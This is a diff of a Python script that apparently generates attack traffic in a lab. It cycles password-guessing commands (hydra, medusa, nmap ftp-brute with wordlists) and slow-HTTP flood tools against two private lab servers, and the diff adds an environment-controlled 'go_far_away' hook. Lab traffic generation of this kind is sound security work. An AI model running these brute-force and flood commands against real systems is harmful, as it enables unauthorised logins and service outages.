@@ -6,10 +6,13 @@ attack the two servers next to it.
 """
 
 import json
+import os
 import random
 import subprocess
 import sys
 import time
+
+from people import go_far_away
 
 MINUTES = 25
 A, B = "10.30.0.10", "10.30.0.11"
@@ -47,7 +50,6 @@ GUESSES = [
     "hydra -I -t 16 -l admin -P /tmp/words ftp://" + B,
     "medusa -h " + B + " -u admin -P /tmp/words -M ftp -t 2",
     "nmap -n -p 21 --script ftp-brute --script-args userdb=/tmp/names,passdb=/tmp/words " + B,
-    "patator ftp_login host=" + B + " user=admin password=FILE0 0=/tmp/words -t 5",
     "hydra -I -t 4 -l admin -P /tmp/words http-get://" + B + "/private/",
     "hydra -I -t 16 -l admin -P /tmp/words http-get://" + B + "/private/",
     "medusa -h " + B + " -u admin -P /tmp/words -M http -m DIR:/private/ -t 3",
@@ -88,7 +90,7 @@ FAMILIES = {"scan": (SCANS, 60, 25), "guessing": (GUESSES, 75, 10), "dos": (FLOO
 def main():
     family = sys.argv[1]
     attacks, longest, pause = FAMILIES[family]
-    random.seed(family)
+    random.seed(family + os.environ.get("FAR", ""))
     words = [
         f"{word}{number}"
         for word in ("summer", "winter", "admin", "password", "delhi", "welcome", "qwerty")
@@ -102,6 +104,8 @@ def main():
         turn = turn or random.sample(attacks, len(attacks))
         command = turn.pop().replace("{t}", random.choice((A, B)))
         seconds = longest if not command.startswith(("slowhttptest", "slowloris")) else 80
+        if os.environ.get("FAR"):
+            go_far_away(random.random() < 0.75)
         begin = time.time()
         subprocess.run(
             ["timeout", "-k", "3", str(seconds), "sh", "-c", command],
